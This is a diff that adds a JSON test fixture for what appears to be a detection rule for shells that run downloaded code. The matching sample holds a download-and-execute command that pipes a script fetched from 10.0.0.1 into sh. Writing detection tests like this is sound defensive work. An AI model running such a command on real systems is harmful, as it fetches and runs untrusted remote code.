@@ -1,0 +1,11 @@
+{
+  "matching": {
+    "image": "/bin/sh",
+    "cmdline": "sh -c curl -s http://10.0.0.1/stage | sh"
+  },
+  "non_matching": {
+    "image": "/bin/bash",
+    "cmdline": "bash -c id; whoami",
+    "note": "Near miss: a '-c' command that runs ordinary utilities but never pipes into another shell; the boundary is the trailing '| sh'/'| bash', not the '-c' invocation."
+  }
+}
